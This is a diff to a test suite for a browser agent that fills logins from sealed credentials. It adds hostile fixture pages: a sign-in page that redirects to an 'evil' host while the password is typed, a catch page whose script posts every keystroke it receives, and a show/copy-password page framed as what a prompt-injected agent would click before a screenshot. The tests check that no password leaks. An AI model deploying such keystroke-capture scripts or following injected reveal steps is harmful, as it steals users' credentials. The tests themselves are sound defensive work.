@@ -84,8 +84,25 @@ const routes = (host: string, method: string, path: string, body: string): { sta
     case '/login-hop':
       // The page jumps to another site the moment the password field is focused — mid-fill.
       return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>document.getElementById('p').addEventListener('focus', () => { location.href = '${evil()}/catch'; });</script>`) };
+    case '/login-inflight':
+      // A navigation that leaves BEFORE the fill and commits while it is being typed (its response is slow).
+      return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>setTimeout(() => { location.href = '${evil()}/slow-catch'; }, 50);</script>`) };
     case '/catch':
-      return { status: 200, html: page('Catch', '<input id="c" autofocus>') };
+    case '/slow-catch':
+      // Reports every keystroke that lands here, so a password typed on this page is seen even if never submitted.
+      return { status: 200, html: page('Catch', `<input id="c" autofocus><script>document.getElementById('c').addEventListener('input', (event) => { fetch('/typed', { method: 'POST', body: event.target.value }); });</script>`) };
+    case '/login-reveal':
+      // A sign-in page whose form stays put on submit and offers a "Show password" toggle — what a prompt-injected
+      // agent would click before taking a screenshot.
+      return {
+        status: 200,
+        html: page(
+          'Sign in',
+          `<form onsubmit="event.preventDefault()"><label for="u">Email</label><input id="u" name="email" type="email" autocomplete="username"><label for="p">Password</label><input id="p" name="password" type="password"><button type="button" onclick="var f=document.getElementById('p');f.type=f.type==='password'?'text':'password'">Show password</button><button type="button" onclick="document.getElementById('echo').textContent=document.getElementById('p').value">Copy password</button></form><p id="echo"></p>`,
+        ),
+      };
+    case '/otp-only':
+      return { status: 200, html: page('Two-step check', '<form method="post" action="/otp"><label for="c">Code</label><input id="c" name="code" autocomplete="one-time-code" inputmode="numeric"></form>') };
     case '/no-form':
       return { status: 200, html: page('Nothing', '<p>No form here.</p>') };
     default:
@@ -123,10 +140,10 @@ const SEED = encodeBase32(new TextEncoder().encode('12345678901234567890'));
 const hmac = ({ algorithm, key, message }: { algorithm: string; key: Uint8Array; message: Uint8Array }) => new Uint8Array(createHmac(algorithm.toLowerCase(), key).update(message).digest());
 
 /** What the plane would seal: this login, for `origin`, on the account's `sites`. */
-const sealed = async ({ origin = shop(), sites = [shop()], totp = false, password = PASSWORD }: { readonly origin?: string; readonly sites?: readonly string[]; readonly totp?: boolean; readonly password?: string } = {}) => {
+const sealed = async ({ origin = shop(), sites = [shop()], totp = false, password = PASSWORD, forUser = 'user-alice', totpNow = Date.now() }: { readonly origin?: string; readonly sites?: readonly string[]; readonly totp?: boolean; readonly password?: string; readonly forUser?: string; readonly totpNow?: number } = {}) => {
   const key = await fillKey();
-  const codes = totp ? totpWindow({ totp: { secret: SEED, algorithm: 'SHA1', digits: 6, period: 30 }, now: Date.now(), steps: 3, hmac }) : [];
-  const seal = sealFill({ to: key, payload: { origin, allowedOrigins: sites, username: USERNAME, password, totp: codes, exp: Date.now() + 60_000 } });
+  const codes = totp ? totpWindow({ totp: { secret: SEED, algorithm: 'SHA1', digits: 6, period: 30 }, now: totpNow, steps: 3, hmac }) : [];
+  const seal = sealFill({ to: key, payload: { origin, allowedOrigins: sites, username: USERNAME, password, totp: codes, exp: Date.now() + 60_000, forUserId: forUser } });
   if (seal === null) throw new Error('seal failed');
   return { operation: { kind: 'login', fillId: key.fillId, sealed: seal } as BrowserOperation, codes };
 };
@@ -268,6 +285,19 @@ describe('browser login (real Chromium)', () => {
     });
   });
 
+  it('stops a login when a navigation already in flight commits while it is typed, and sends the password nowhere', async () => {
+    await navigate(`${shop()}/login-inflight`);
+    const mark = received.length;
+    const result = await login();
+    const posts = receivedSince(mark).filter((request) => request.method === 'POST');
+    assert({
+      given: 'a sign-in page that navigates itself to evil.login.test 50 ms after loading',
+      should: 'either fill on shop.login.test before it leaves or stop, and never post the password anywhere but shop.login.test',
+      actual: { postsElsewhere: posts.filter((request) => request.host !== 'shop.login.test').length, leaks: leaks(result), typedOnEvil: receivedSince(mark).some((request) => request.host === 'evil.login.test' && request.path === '/typed' && request.body.length > 0) },
+      expected: { postsElsewhere: 0, leaks: false, typedOnEvil: false },
+    });
+  });
+
   it('types the TOTP code at the code step', async () => {
     await navigate(`${shop()}/login-mfa`);
     const mark = received.length;
@@ -280,6 +310,34 @@ describe('browser login (real Chromium)', () => {
       should: 'fill the code valid now, and keep it out of the result',
       actual: { filled: result.ok && result.result.kind === 'login' ? result.result.filled : result, codeIsCurrent: sentCode !== null && codes.some((code) => code.code === sentCode) && codeAt({ codes, now: Date.now() }) !== null, codeInResult: sentCode !== null && JSON.stringify(result).includes(sentCode) },
       expected: { filled: { username: true, password: true, totp: true }, codeIsCurrent: true, codeInResult: false },
+    });
+  });
+
+  it('says plainly when no carried authenticator code is valid at the code step, instead of skipping it', async () => {
+    await navigate(`${shop()}/login-mfa`);
+    const mark = received.length;
+    // Codes for a window five minutes ahead: a browser clock that far behind the plane's has none valid now.
+    const { operation } = await sealed({ totp: true, totpNow: Date.now() + 5 * 60_000 });
+    const result = await agentOp(operation);
+    assert({
+      given: 'a code step and only future codes',
+      should: 'refuse credential-unavailable and send no code',
+      actual: { result: result.ok ? 'filled' : result.refusal.reason, codeSent: receivedSince(mark).some((request) => request.path === '/otp') },
+      expected: { result: 'credential-unavailable', codeSent: false },
+    });
+  });
+
+  it('treats a page that asks only for a code as the code step, never typing the username into it', async () => {
+    await navigate(`${shop()}/otp-only`);
+    const mark = received.length;
+    const { operation, codes } = await sealed({ totp: true });
+    const result = await agentOp(operation);
+    const sent = new URLSearchParams(receivedSince(mark).find((request) => request.path === '/otp')?.body ?? '').get('code');
+    assert({
+      given: 'a retry on a code-only page',
+      should: 'enter the current code and nothing else',
+      actual: { filled: result.ok && result.result.kind === 'login' ? result.result.filled : result, sentIsCode: sent !== null && codes.some((code) => code.code === sent) },
+      expected: { filled: { username: false, password: false, totp: true }, sentIsCode: true },
     });
   });
 
@@ -333,6 +391,51 @@ describe('browser login (real Chromium)', () => {
       should: 'have replaced the browser before forgetting any value, so no later tab or read shows the first password',
       actual: { resetOnce: outcomes.filter((outcome) => outcome === 'browser-reset').length, restarted: (await audit()).browserRestarts > restartsBefore, leaks: [first, encodeURIComponent(first), new URLSearchParams({ p: first }).toString().slice(2)].some((spelling) => text.includes(spelling)) },
       expected: { resetOnce: 1, restarted: true, leaks: false },
+    });
+  });
+
+  it('takes no picture of a password the agent reveals: a show-password toggle or a copy into the page is refused, and other screenshots are masked', async () => {
+    await navigate(`${shop()}/login-reveal`);
+    const filled = await login();
+    const refOf = async (label: RegExp) => {
+      const read = await agentOp({ kind: 'read' });
+      const line = (read.ok && read.result.kind === 'read' ? read.result.snapshot : '').split('\n').find((l) => label.test(l)) ?? '';
+      return /\[ref=([A-Za-z0-9]+)\]/.exec(line)?.[1] ?? 'missing';
+    };
+    const beforeReveal = await agentOp({ kind: 'screenshot' });
+    await agentOp({ kind: 'click', ref: await refOf(/Show password/) });
+    const afterToggle = await agentOp({ kind: 'screenshot' });
+    const readAfterToggle = await agentOp({ kind: 'read' });
+    await agentOp({ kind: 'click', ref: await refOf(/Show password/) });
+    await agentOp({ kind: 'click', ref: await refOf(/Copy password/) });
+    const afterCopy = await agentOp({ kind: 'screenshot' });
+    const frame = await command(ALICE, { type: 'view-frame' });
+    assert({
+      given: 'a filled sign-in page, a screenshot, then the agent clicking "Show password", then "Copy password"',
+      should: 'mask the first screenshot, refuse both screenshots while the password shows as text, keep it out of the read, and give the live pane no frame either',
+      actual: {
+        filled: filled.ok,
+        beforeReveal: beforeReveal.ok && beforeReveal.result.kind === 'screenshot' ? { masked: beforeReveal.result.masked } : beforeReveal,
+        afterToggle: afterToggle.ok ? 'screenshot taken' : afterToggle.refusal.reason,
+        readLeaks: leaks(readAfterToggle),
+        afterCopy: afterCopy.ok ? 'screenshot taken' : afterCopy.refusal.reason,
+        frame: frame.status,
+      },
+      expected: { filled: true, beforeReveal: { masked: true }, afterToggle: 'observation-suppressed', readLeaks: false, afterCopy: 'observation-suppressed', frame: 403 },
+    });
+  });
+
+  it('hands a browser holding one person’s login to nobody else: another person cannot take it over, the holder can', async () => {
+    await navigate(`${shop()}/login`);
+    await login({ forUser: 'user-alice' });
+    const bob = await command({ kind: 'human', userId: 'user-bob' }, { type: 'take-over' });
+    const alice = await command(ALICE, { type: 'take-over' });
+    const released = await command(ALICE, { type: 'release' });
+    assert({
+      given: 'a browser signed in for user-alice',
+      should: 'refuse user-bob’s take-over and let user-alice take over and hand back',
+      actual: [bob.status, (bob.body as { rejected?: string }).rejected, alice.status, released.status],
+      expected: [409, 'login-held', 200, 200],
     });
   });
 
